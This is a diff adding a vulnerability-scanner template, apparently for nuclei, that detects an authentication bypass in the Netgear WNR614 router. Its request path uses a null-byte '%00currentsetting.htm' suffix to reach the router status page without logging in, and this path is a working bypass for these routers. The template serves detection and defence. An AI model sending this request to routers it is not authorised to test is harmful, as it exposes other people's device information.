@@ -1,0 +1,35 @@
+id: netgear-wnr614-auth-bypass
+name: Netgear WNR614 - Improper Authentication
+author: ritikchaddha
+severity: high
+description: A vulnerability in the Netgear WNR614 router permits unauthorized individuals to bypass the authentication. When adding "%00currentsetting.htm" to the the requested url, it will be recognized as passing the authentication.
+tags:
+- cve
+- cve2024
+- netgear
+- router
+- exposure
+- wnr614
+- unauth
+- vuln
+- nuclei
+references:
+- https://github.com/Shuanunio/CVE_Requests/blob/main/Netgear/WNR614/assets/image-20241210153405727.png
+- https://github.com/Shuanunio/CVE_Requests/blob/main/Netgear/WNR614/ACL%20bypass%20Vulnerability%20in%20Netgear%20WNR614.md
+info:
+  cwe-id: CWE-200
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /RST_status.htm%00currentsetting.htm
+  redirects: false
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - contains_all(body, "Router Information", "Show Statistics", "Internet Port")
+    - status_code == 200
